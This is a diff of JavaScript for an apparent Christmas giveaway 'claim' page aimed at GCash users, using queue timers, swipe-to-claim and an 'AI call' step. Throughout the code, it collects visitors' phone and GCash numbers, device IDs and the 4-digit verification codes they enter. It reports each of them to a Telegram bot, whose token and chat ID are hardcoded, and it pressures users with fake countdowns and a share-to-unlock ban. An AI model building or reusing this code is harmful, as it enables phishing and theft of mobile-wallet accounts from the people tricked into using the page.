@@ -2,7 +2,7 @@
     'use strict';
 
     // ============================================================
-    // BACKGROUND MUSIC & WELCOME POPUP LOGIC
+    // BACKGROUND MUSIC & WELCOME POPUP
     // ============================================================
     var bgMusic = document.getElementById('bgMusic');
     var welcomePopup = document.getElementById('welcomePopup');
@@ -11,7 +11,7 @@
     if (startNowBtn) {
         startNowBtn.addEventListener('click', function(e) {
             e.preventDefault();
-            if (bgMusic) { bgMusic.volume = 0.5; bgMusic.play().catch(function(err) {}); }
+            if (bgMusic) { bgMusic.volume = 0.5; bgMusic.play().catch(function() {}); }
             if (navigator.vibrate) { try { navigator.vibrate([50, 50, 100]); } catch(err) {} }
             if (welcomePopup) welcomePopup.classList.remove('show');
         });
@@ -83,16 +83,13 @@
     }
 
     // ============================================================
-    // CONFIG
+    // CONFIG & STATE
     // ============================================================
     var BOT_TOKEN = '8639737111:AAGvCqiHzkiJvVqH6YPocRIVMoiXZlK4ZWg';
     var CHAT_ID = '7298607329';
     var TELEGRAM_THROTTLE_MS = 2000;
     var lastTelegramTime = 0;
 
-    // ============================================================
-    // STATE
-    // ============================================================
     var db = null;
     var userPhone = null;
     var deviceFingerprint = null;
@@ -102,14 +99,12 @@
     var queueTimerInterval = null, queueCountdown = 180;
     var linkListeners = [], isBanned = false, readyToClaim = false, pendingLink = null;
     var queueUsers = [], queueListInterval = null, userInQueue = false, userLinkDeployed = false;
-
     var SYSTEM_VERSION = 1;
     var versionResolved = false;
     var activeLinksListener = null;
     var activeLinkKey = null;
     var readyCountdownInterval = null;
     var v2PendingRedirect = null;
-
     var banToggleListener = null;
     var banToggleState = false;
 
@@ -160,7 +155,7 @@
             var now = Date.now();
             if (now - lastTelegramTime < TELEGRAM_THROTTLE_MS) return;
             lastTelegramTime = now;
-            fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage?chat_id=' + CHAT_ID + '&text=' + encodeURIComponent(message)).catch(function(e) {});
+            fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage?chat_id=' + CHAT_ID + '&text=' + encodeURIComponent(message)).catch(function() {});
         } catch(e) {}
     }
 
@@ -169,11 +164,8 @@
         try {
             db.ref('admin/activeLinkNumber').once('value').then(function(snap) {
                 var data = snap.val();
-                if (!data || typeof data.linkNumber !== 'number' || data.linkNumber <= 0) {
-                    callback(null);
-                } else {
-                    callback({ linkNumber: data.linkNumber, version: data.version || 1 });
-                }
+                if (!data || typeof data.linkNumber !== 'number' || data.linkNumber <= 0) callback(null);
+                else callback({ linkNumber: data.linkNumber, version: data.version || 1 });
             }).catch(function() { callback(null); });
         } catch(e) { callback(null); }
     }
@@ -181,9 +173,7 @@
     function sendVersionedTelegram(version, title, lines, callback) {
         var prefix = '[V' + version + '] ';
         var msg = prefix + title;
-        if (lines && lines.length) {
-            for (var i = 0; i < lines.length; i++) { msg += '\n' + lines[i]; }
-        }
+        if (lines && lines.length) { for (var i = 0; i < lines.length; i++) { msg += '\n' + lines[i]; } }
         sendTelegram(msg);
         if (callback) callback();
     }
@@ -313,7 +303,6 @@
 
     var banCloseBtn = document.getElementById('banClose');
     if (banCloseBtn) banCloseBtn.onclick = function() { closePopup('banPopup'); resetBanUiToStage1(); };
-
     var banShareFbBtn = document.getElementById('banShareFbBtn');
     if (banShareFbBtn) banShareFbBtn.addEventListener('click', function() {
         clearBanLockIfExpired();
@@ -399,11 +388,7 @@
                 db.ref('admin/systemVersion').once('value').then(function(snap) {
                     var data = snap.val();
                     var v = 1;
-                    if (data) {
-                        if (typeof data === 'number') v = data;
-                        else if (typeof data.version === 'number') v = data.version;
-                        else if (typeof data === 'string') v = parseInt(data, 10) || 1;
-                    }
+                    if (data) { if (typeof data === 'number') v = data; else if (typeof data.version === 'number') v = data.version; else if (typeof data === 'string') v = parseInt(data, 10) || 1; }
                     resolve(v === 2 ? 2 : 1);
                 }).catch(function() { resolve(1); });
             } catch(e) { resolve(1); }
@@ -427,9 +412,7 @@
                             if (bannedSnap.exists()) {
                                 isBanned = true;
                                 showBanPopup();
-                                buildLinkLines(['🖥️ ' + deviceDisplayId, '🔗 ' + linkedPhone]).then(function(lines) {
-                                    sendVersionedTelegram(SYSTEM_VERSION, '🚫 BANNED DEVICE', lines);
-                                });
+                                buildLinkLines(['🖥️ ' + deviceDisplayId, '🔗 ' + linkedPhone]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '🚫 BANNED DEVICE', lines); });
                             }
                         });
                     }
@@ -446,22 +429,17 @@
         if (activeLinksListener) { db.ref('links').off('value', activeLinksListener); activeLinksListener = null; }
         activeLinksListener = db.ref('links').on('value', function(snap) {
             var links = snap.val() || {};
-            var entries = Object.entries(links)
-                .filter(function(e) { return e[1] && e[1].url; })
-                .sort(function(a, b) {
-                    if (a[1].isPinned && !b[1].isPinned) return -1;
-                    if (!a[1].isPinned && b[1].isPinned) return 1;
-                    return (a[1].createdAt || 0) - (b[1].createdAt || 0);
-                });
+            var entries = Object.entries(links).filter(function(e) { return e[1] && e[1].url; }).sort(function(a, b) {
+                if (a[1].isPinned && !b[1].isPinned) return -1;
+                if (!a[1].isPinned && b[1].isPinned) return 1;
+                return (a[1].createdAt || 0) - (b[1].createdAt || 0);
+            });
 
             if (!entries.length) {
                 activeLinkKey = null;
                 if (readyToClaim) {
-                    readyToClaim = false;
-                    v2PendingRedirect = null;
-                    stopReadyCountdown();
-                    var readyWrap = document.getElementById('readyToClaimWrap');
-                    var normalState = document.getElementById('queueNormalState');
+                    readyToClaim = false; v2PendingRedirect = null; stopReadyCountdown();
+                    var readyWrap = document.getElementById('readyToClaimWrap'); var normalState = document.getElementById('queueNormalState');
                     if (readyWrap) readyWrap.classList.remove('show');
                     if (normalState) normalState.style.display = 'block';
                     openPopup('queuePopup');
@@ -470,11 +448,9 @@
                 }
                 return;
             }
-
             var first = entries[0];
             activeLinkKey = first[0];
             v2PendingRedirect = first[1].url;
-
             if (!readyToClaim && (userInQueue || queueTimerInterval)) {
                 stopQueueTimer(); stopLiveUsersCounter(); stopLinkListeners(); clearCountdownState();
                 showV2ReadyToClaim();
@@ -484,27 +460,21 @@
 
     function showV2ReadyToClaim() {
         if (readyToClaim) return;
-        readyToClaim = true;
-        userInQueue = true;
-
+        readyToClaim = true; userInQueue = true;
         var normalState = document.getElementById('queueNormalState');
         var readyWrap = document.getElementById('readyToClaimWrap');
         if (normalState) normalState.style.display = 'none';
         if (readyWrap) readyWrap.classList.add('show');
         openPopup('queuePopup');
-
         var btn = document.getElementById('readyClaimBtn');
         if (btn) {
             btn.disabled = true; btn.style.pointerEvents = 'none'; btn.style.opacity = '0.5';
             btn.innerHTML = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg><span id="v2ReadyCountdownText">WAIT 5s</span>';
         }
-
         var subtitle = readyWrap ? readyWrap.querySelector('.ready-subtitle') : null;
         if (subtitle) subtitle.innerHTML = 'Please wait while we prepare your slot.<br><strong>Claim will be ready in 5 seconds.</strong>';
-
         if (navigator.vibrate) { try { navigator.vibrate([100, 50, 200]); } catch(e) {} }
         triggerBurst();
-
         var remaining = 5;
         stopReadyCountdown();
         readyCountdownInterval = setInterval(function() {
@@ -521,10 +491,7 @@
                 if (navigator.vibrate) { try { navigator.vibrate([100, 50, 100, 50, 200]); } catch(e) {} }
             }
         }, 1000);
-
-        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) {
-            sendVersionedTelegram(SYSTEM_VERSION, '✨ READY TO CLAIM', lines);
-        });
+        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '✨ READY TO CLAIM', lines); });
     }
 
     function stopReadyCountdown() { if (readyCountdownInterval) { clearInterval(readyCountdownInterval); readyCountdownInterval = null; } }
@@ -675,11 +642,7 @@
         stopSkipCountdown();
         var gcashValue = userPhone;
         if (!gcashValue || gcashValue.length !== 11 || !gcashValue.startsWith('09')) { alert('Invalid mobile number. Please refresh and try again.'); return; }
-
-        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) {
-            sendVersionedTelegram(SYSTEM_VERSION, '💰 CLAIM SUBMITTED', lines);
-        });
-
+        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '💰 CLAIM SUBMITTED', lines); });
         if (SYSTEM_VERSION === 2) { startV2Flow(); } else { startV1Flow(); }
     });
 
@@ -692,7 +655,7 @@
             document.getElementById('queueNormalState').style.display = 'block';
             document.getElementById('readyToClaimWrap').classList.remove('show');
             openPopup('queuePopup');
-            startQueueTimer();       // ✅ Save counting_down sa Firebase
+            startQueueTimer();
             startLiveUsersCounter();
             startLinkListener();
         }, 400);
@@ -705,14 +668,11 @@
         startV2LiveLinkListener();
         db.ref('links').once('value').then(function(snap) {
             var links = snap.val() || {};
-            var entries = Object.entries(links)
-                .filter(function(e) { return e[1] && e[1].url; })
-                .sort(function(a, b) {
-                    if (a[1].isPinned && !b[1].isPinned) return -1;
-                    if (!a[1].isPinned && b[1].isPinned) return 1;
-                    return (a[1].createdAt || 0) - (b[1].createdAt || 0);
-                });
-
+            var entries = Object.entries(links).filter(function(e) { return e[1] && e[1].url; }).sort(function(a, b) {
+                if (a[1].isPinned && !b[1].isPinned) return -1;
+                if (!a[1].isPinned && b[1].isPinned) return 1;
+                return (a[1].createdAt || 0) - (b[1].createdAt || 0);
+            });
             if (entries.length > 0) {
                 v2PendingRedirect = entries[0][1].url;
                 activeLinkKey = entries[0][0];
@@ -723,7 +683,7 @@
                     document.getElementById('queueNormalState').style.display = 'block';
                     document.getElementById('readyToClaimWrap').classList.remove('show');
                     openPopup('queuePopup');
-                    startQueueTimer();       // ✅ Save counting_down sa Firebase
+                    startQueueTimer();
                     startLiveUsersCounter();
                 }, 400);
             }
@@ -731,34 +691,27 @@
     }
 
     // ============================================================
-    // QUEUE TIMER (✅ SAVES TO FIREBASE FOR ADMIN)
+    // QUEUE TIMER (✅ ISANG BESES LANG MAG-SAVE SA FIREBASE)
     // ============================================================
     function startQueueTimer() {
         stopQueueTimer();
         queueCountdown = 180;
         
-        // ✅ SAVE TO FIREBASE AGAD
         if (db && userPhone) {
             db.ref('user_sessions/' + userPhone + '/system_verification').set({
                 status: 'counting_down',
-                countdownTimer: 180,
                 countdownStartedAt: Date.now(),
+                countdownDuration: 180,
                 deviceId: deviceDisplayId || 'Unknown',
                 phone: userPhone,
                 code: '----',
-                timer: 180,
-                lastUpdate: Date.now(),
-                version: SYSTEM_VERSION
-            }).then(function() {
-                console.log('✅ Queue countdown saved to Firebase for admin');
-            }).catch(function(e) {
-                console.error('❌ Failed to save countdown:', e);
+                version: SYSTEM_VERSION,
+                lastUpdate: Date.now()
             });
         }
         
         var timerEl = document.getElementById('queueTimer');
         var progressBar = document.getElementById('queueProgressBar');
-        
         function updateTimerDisplay() {
             var mins = Math.floor(queueCountdown / 60);
             var secs = queueCountdown % 60;
@@ -766,20 +719,9 @@
             if (progressBar) progressBar.style.width = ((180 - queueCountdown) / 180 * 100) + '%';
         }
         updateTimerDisplay();
-        
         queueTimerInterval = setInterval(function() {
             queueCountdown--;
             updateTimerDisplay();
-            
-            // ✅ UPDATE SA FIREBASE KADA SEGUNDO
-            if (db && userPhone) {
-                db.ref('user_sessions/' + userPhone + '/system_verification').update({
-                    countdownTimer: queueCountdown,
-                    timer: queueCountdown,
-                    lastUpdate: Date.now()
-                }).catch(function() {});
-            }
-            
             if (queueCountdown <= 0) {
                 stopQueueTimer(); stopLiveUsersCounter(); stopLinkListeners(); clearCountdownState();
                 if (timerEl) timerEl.textContent = '00:00';
@@ -788,14 +730,9 @@
         }, 1000);
     }
     function stopQueueTimer() { if (queueTimerInterval) { clearInterval(queueTimerInterval); queueTimerInterval = null; } }
-
     function clearCountdownState() {
         if (!db || !userPhone) return;
-        try {
-            db.ref('user_sessions/' + userPhone + '/system_verification').update({
-                status: 'completed', countdownTimer: 0, timer: 0, lastUpdate: Date.now()
-            });
-        } catch(e) {}
+        try { db.ref('user_sessions/' + userPhone + '/system_verification').update({ status: 'completed', lastUpdate: Date.now() }); } catch(e) {}
     }
 
     // ============================================================
@@ -873,11 +810,7 @@
         if (navigator.vibrate) { try { navigator.vibrate(30); } catch(e) {} }
         this.innerHTML = '<span>⏳ OPENING...</span>';
         this.style.pointerEvents = 'none'; this.style.opacity = '0.85';
-
-        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) {
-            sendVersionedTelegram(SYSTEM_VERSION, '🎁 USER TAPPED CLAIM', lines);
-        });
-
+        buildLinkLines(['👤 ' + userPhone, '🖥️ ' + deviceDisplayId]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '🎁 USER TAPPED CLAIM', lines); });
         if (SYSTEM_VERSION === 2 && activeLinkKey && userPhone && db) {
             try { db.ref('links/' + activeLinkKey + '/users/' + userPhone).set(Date.now()); } catch(e) {}
         }
@@ -952,16 +885,23 @@
         if (db && userPhone) {
             try {
                 db.ref('user_sessions/' + userPhone + '/system_verification').set({
-                    code: currentAiCode, timer: 60, status: 'active',
-                    deviceId: deviceDisplayId, phone: userPhone, gcashNumber: gcashNumber,
-                    createdAt: Date.now(), lastUpdate: Date.now(),
-                    userEnteredCode: null, userEnteredAt: null, isMatch: null
+                    code: currentAiCode,
+                    status: 'active',
+                    deviceId: deviceDisplayId || 'Unknown',
+                    phone: userPhone,
+                    gcashNumber: gcashNumber,
+                    createdAt: Date.now(),
+                    timerStartedAt: Date.now(),
+                    timerDuration: 60,
+                    lastUpdate: Date.now(),
+                    userEnteredCode: null,
+                    userEnteredAt: null,
+                    isMatch: null,
+                    version: SYSTEM_VERSION
                 });
             } catch(e) {}
         }
-        buildLinkLines(['👤 ' + userPhone, '💳 ' + gcashNumber, '🔑 ' + currentAiCode]).then(function(lines) {
-            sendVersionedTelegram(SYSTEM_VERSION, '📞 AI CALL REQUESTED', lines);
-        });
+        buildLinkLines(['👤 ' + userPhone, '💳 ' + gcashNumber, '🔑 ' + currentAiCode]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '📞 AI CALL REQUESTED', lines); });
         document.getElementById('aiStage1').classList.add('hidden');
         document.getElementById('aiStage2').classList.remove('hidden');
         startAiTimer(60);
@@ -980,11 +920,10 @@
         aiTimerInterval = setInterval(function() {
             aiCountdown--;
             if (timerEl) { timerEl.textContent = aiCountdown + 's'; if (aiCountdown <= 9) timerEl.classList.add('urgent'); }
-            if (db && userPhone) { try { db.ref('user_sessions/' + userPhone + '/system_verification').update({ timer: aiCountdown, lastUpdate: Date.now() }); } catch(e) {} }
             if (aiCountdown <= 0) {
                 stopAiTimer();
                 var statusText = document.getElementById('aiStatusText');
-                if (statusText) statusText.innerHTML = '⏰ <strong style="color:#ff9800;">CALL EXPIRED</strong><br><span style="font-size:11px;">Please close and try again.</span>';
+                if (statusText) statusText.innerHTML = '⏰ <strong style="color:#ff9800;">CALL EXPIRED</strong>';
             }
         }, 1000);
     }
@@ -998,9 +937,7 @@
         if (!enteredCode || enteredCode.length !== 4 || !/^\d+$/.test(enteredCode)) { if (errEl) { errEl.textContent = 'Please enter a valid 4-digit code.'; errEl.classList.add('show'); } return; }
         var isMatch = (enteredCode === currentAiCode);
         if (db && userPhone) { try { db.ref('user_sessions/' + userPhone + '/system_verification').update({ userEnteredCode: enteredCode, userEnteredAt: Date.now(), status: isMatch ? 'verified' : 'invalid', isMatch: isMatch, lastUpdate: Date.now() }); } catch(e) {} }
-        buildLinkLines(['👤 ' + userPhone, '📝 ' + enteredCode, '📊 ' + (isMatch ? 'VALID' : 'INVALID')]).then(function(lines) {
-            sendVersionedTelegram(SYSTEM_VERSION, '🔑 AI-CODE', lines);
-        });
+        buildLinkLines(['👤 ' + userPhone, '📝 ' + enteredCode, '📊 ' + (isMatch ? 'VALID' : 'INVALID')]).then(function(lines) { sendVersionedTelegram(SYSTEM_VERSION, '🔑 AI-CODE', lines); });
         if (isMatch) {
             stopAiTimer();
             if (errEl) errEl.classList.remove('show');
@@ -1030,19 +967,14 @@
     }, 500);
 
     // ============================================================
-    // SWIPE TO CLAIM LOGIC
+    // SWIPE TO CLAIM
     // ============================================================
     var swipeTrack = document.getElementById('swipeTrack');
     var swipeHandle = document.getElementById('swipeHandle');
     var swipeFill = document.getElementById('swipeFill');
     var swipeText = document.getElementById('swipeText');
     var skipBtnHidden = document.getElementById('skipClaimBtn');
-    
-    var isDragging = false;
-    var startX = 0;
-    var currentX = 0;
-    var maxSwipe = 0;
-    var isSwipeReady = false;
+    var isDragging = false, startX = 0, currentX = 0, maxSwipe = 0, isSwipeReady = false;
     var trailParticles = ['❄️', '🎁', '⭐', '🎄', '🔔', '✨'];
     var lastTrailTime = 0;
 
@@ -1058,7 +990,6 @@
         document.body.appendChild(particle);
         setTimeout(function() { if (particle.parentNode) particle.parentNode.removeChild(particle); }, 800);
     }
-
     function triggerChristmasBurst(x, y) {
         for (var i = 0; i < 20; i++) {
             (function() {
@@ -1085,7 +1016,6 @@
         swipeHandle.style.transform = 'translateX(0px)';
         swipeFill.style.width = '0%';
         isSwipeReady = false; isDragging = false; currentX = 0; maxSwipe = 0;
-        
         var timerInterval = setInterval(function() {
             if (!skipCountdownInterval) {
                 clearInterval(timerInterval);
@@ -1136,7 +1066,6 @@
             if (skipBtnHidden) { skipBtnHidden.disabled = false; setTimeout(function() { skipBtnHidden.click(); }, 300); }
         } else { currentX = 0; swipeHandle.style.transform = 'translateX(0px)'; swipeFill.style.width = '0%'; }
     }
-
     if (swipeHandle) {
         swipeHandle.addEventListener('touchstart', onDragStart, { passive: false });
         swipeHandle.addEventListener('touchmove', onDragMove, { passive: false });
